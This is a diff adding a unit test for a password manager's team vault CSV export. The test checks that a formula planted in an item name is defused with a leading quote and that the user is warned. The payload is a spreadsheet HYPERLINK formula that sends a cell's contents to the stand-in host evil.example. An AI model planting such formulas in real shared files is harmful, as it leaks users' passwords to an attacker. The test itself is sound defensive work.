@@ -287,6 +287,31 @@ describe("export page: teams", () => {
     w.session.dispose();
   });
 
+  it("a team's plain CSV defuses formulas another member could have planted, and says so", async () => {
+    const w = await teamWorld();
+    const teamId = await w.session.account!.createTeam("Ops");
+    await w.session.account!.team(teamId)!.vault.saveItem(null, newItemPayload({ name: '=HYPERLINK("https://evil.example/?"&D2,"x")', password: "-pw" }), null);
+    await w.session.syncAndWait();
+    const download = vi.fn();
+    const user = userEvent.setup();
+    render(
+      <SessionProvider session={w.session}>
+        <MemoryRouter initialEntries={[`/vault/export?space=${teamId}`]}>
+          <ExportPage download={download} />
+        </MemoryRouter>
+      </SessionProvider>,
+    );
+    await user.click(screen.getByRole("radio", { name: "Export this team" }));
+    await user.click(screen.getByRole("radio", { name: /csv/i }));
+    expect(screen.getByText(/get a ' in front/)).toBeTruthy();
+    await user.type(screen.getByLabelText("Master password"), w.server.password);
+    await user.click(screen.getByRole("button", { name: "Download unencrypted file" }));
+    await waitFor(() => expect(download).toHaveBeenCalled());
+    const team = download.mock.calls[0]![1] as string;
+    expect(team.split("\n")[1]).toBe(`,"'=HYPERLINK(""https://evil.example/?""&D2,""x"")",,'-pw,,,`);
+    w.session.dispose();
+  });
+
   it("a personal vault is offered as Export this vault, with no team activity log claim", async () => {
     const w = await teamWorld();
     const vaultId = await w.session.account!.createVault("Hobby");
